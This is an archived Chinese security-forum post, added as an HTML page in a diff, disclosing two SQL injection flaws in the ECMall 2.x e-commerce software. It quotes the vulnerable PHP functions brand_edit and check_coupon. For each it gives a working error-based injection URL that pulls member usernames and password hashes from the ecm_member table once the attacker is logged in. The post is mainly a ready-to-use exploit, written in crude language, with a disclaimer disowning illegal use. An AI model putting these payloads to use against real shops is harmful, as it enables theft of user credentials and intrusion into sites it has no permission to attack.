@@ -1,0 +1,175 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>ECMall 2.x 两枚注射</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>ECMall 2.x 两枚注射</h1>
+
+<div class="meta">
+
+作者：Rices
+
+<br>
+
+发布时间：2012-06-23 06:14:12
+
+<br>
+
+浏览：5897
+
+&nbsp;&nbsp;
+
+评论：34
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">ECMall 2.x 两枚注射</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-06-23 06:14:12</span>
+<span class="meta_comments"><a href="articles-20441.html#comments">34</a></span>
+                        <span class="meta_author"><a href="members-profile-5336.html" title="Rices" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Rices</a></span>
+                        <span class="meta_eyes">5897</span>
+                        <span class="meta_thumbs_up">4</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><font color="#ff0000">这程序放眼望去 各种白痴注入.... 这里随便发两个吧&nbsp;&nbsp;顺便骂下电信&nbsp;&nbsp;害的我现在下载速度只有几k 啥都干不了了 加载土司发帖页面都困难 我容易么我</font><img src="images/smilies/default/bq10.gif" smilieid="372" border="0" alt=""><img src="images/smilies/default/bq10.gif" smilieid="372" border="0" alt=""><br>
+<br>
+<br>
+<font color="#0000ff">Fuck one : \app\my_goods.app.php (2290行)</font><div id="code0"><pre><code class="php">&nbsp; &nbsp; function brand_edit()<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$id = $_GET['id']; //程序员是2逼呢<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$brand = $this-&gt;_brand_mod-&gt;find('store_id = ' . $this-&gt;_store_id . ' AND if_show = ' . BRAND_REFUSE . ' AND brand_id = ' . $id); //是2逼呢 还是2逼呢?&nbsp; &nbsp;By.Rices<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$brand = current($brand);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (empty($brand))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$this-&gt;show_warning("not_rights");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;exit;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (!IS_POST)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{ // 省略 .......</code></pre></div><font color="Purple">Fuck one EXP 注册个会员-登录-提交以下即可</font><br>
+<div class="quote"><blockquote>http://site/index.php?app=my_goods&amp;act=brand_edit&amp;id=1%20and(select%201%20from(select%20count(*),concat((select%20(select%20(select%20concat(0x7e27,%20ecm_member.user_name,0x27,0x7e,%20ecm_member.password,0x7e,0x27)%20from%20ecm_member%20limit%200,1))%20from%20information_schema.tables%20limit%200,1),floor(rand(0)*2))x%20from%20information_schema.tables%20group%20by%20x)a)</blockquote></div><br>
+
+<br>
+
+<br>
+<font color="#0000ff">Fuck two : \app\order.app.php (374行)</font><div id="code1"><pre><code class="php">&nbsp; &nbsp; function check_coupon()<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$coupon_sn = $_GET['coupon_sn'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$store_id = $_GET['store_id']; //笑嘻嘻<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (empty($coupon_sn))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$this-&gt;js_result(false);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$coupon_mod =&amp; m('couponsn');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$coupon = $coupon_mod-&gt;get(array(<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'fields' =&gt; 'coupon.*,couponsn.remain_times',<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'conditions' =&gt; "coupon_sn.coupon_sn = '{$coupon_sn}' AND coupon.store_id = " . $store_id, //射射射射射了 By.Rices<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'join'&nbsp;&nbsp;=&gt; 'belongs_to_coupon'));<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//省略........</code></pre></div><font color="Purple">Fuck two EXP 注册个会员-登录-提交以下即可</font><br>
+<div class="quote"><blockquote>http://site/index.php?app=order&amp;act=check_coupon&amp;coupon_sn=1&amp;store_id=1%20and(select%201%20from(select%20count(*),concat((select%20(select%20(select%20concat(0x7e,0x27,%20ecm_member.user_name,0x27,0x7e,%20ecm_member.password,0x7e,0x27)%20from%20ecm_member%20limit%200,1))%20from%20information_schema.tables%20limit%200,1),floor(rand(0)*2))x%20from%20information_schema.tables%20group%20by%20x)a)</blockquote></div><br>
+
+<br>
+<font color="#ff0000">测试:</font><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1206/1206230612c4fe0404f2b20d73.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1206/1206230612c4fe0404f2b20d73.png" class="size-full visible animated" width="462px"></a></div><br>
+<br>
+<strong><font color="#ff0000">免跨省声明: 以上所有言语非本人所写 更非本人所想 如果用于非法更与本人无关!</font></strong></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/53/36_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5336.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">Rices</span></a><span class="posts">154篇文章</span><span class="posts">2133篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
